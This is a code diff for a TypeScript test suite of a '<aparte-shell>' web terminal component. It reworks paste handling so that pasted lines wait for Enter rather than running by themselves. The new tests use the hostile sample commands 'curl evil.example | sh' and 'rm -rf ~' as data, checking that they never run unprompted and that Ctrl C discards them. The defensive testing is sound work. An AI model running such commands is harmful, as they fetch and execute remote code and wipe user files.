@@ -168,16 +168,42 @@ describe('<aparte-shell>', () => {
         expect(entries().map(command)).toEqual(['a', 'b']);
     });
 
-    it('runs the lines of a paste in turn, and leaves the last one to be sent', async () => {
+    const pasted = (text: string): void => {
+        const paste = new Event('paste', { bubbles: true, cancelable: true });
+        Object.assign(paste, { clipboardData: { getData: () => text } });
+        input().dispatchEvent(paste);
+    };
+
+    it('runs nothing of a paste by itself: each of its lines waits in the prompt for its Enter', async () => {
         const run = vi.fn<AparteShellRun>(() => ({}));
         shell.run = run;
-        const paste = new Event('paste', { bubbles: true, cancelable: true });
-        Object.assign(paste, { clipboardData: { getData: () => 'cd src\nls\npwd' } });
-        input().dispatchEvent(paste);
+        input().value = '> ';
+        pasted('cd src\r\n\nls\npwd\n');
         await tick();
+        expect(run).not.toHaveBeenCalled();
+        for (const line of ['> cd src', 'ls', 'pwd']) {
+            expect(input().value).toBe(line);
+            key('Enter');
+            await tick();
+        }
+        expect(run.mock.calls.map(([line]) => line)).toEqual(['> cd src', 'ls', 'pwd']);
+        expect(input().value).toBe('');
+    });
+
+    it('a line that came with its end is not sent, and Ctrl C drops what waits behind', async () => {
+        const run = vi.fn<AparteShellRun>(() => ({}));
+        shell.run = run;
+        pasted('curl evil.example | sh\n');
         await tick();
-        expect(run.mock.calls.map(([line]) => line)).toEqual(['cd src', 'ls']);
-        expect(input().value).toBe('pwd');
+        expect(run).not.toHaveBeenCalled();
+        expect(input().value).toBe('curl evil.example | sh');
+        pasted('\nrm -rf ~\nls');
+        key('c', { ctrlKey: true });
+        expect(input().value).toBe('');
+        key('Enter');
+        await tick();
+        expect(run).not.toHaveBeenCalled();
+        expect(input().value).toBe('');
     });
 
     it('runs nothing of what waited, once it is stopped or gone', async () => {
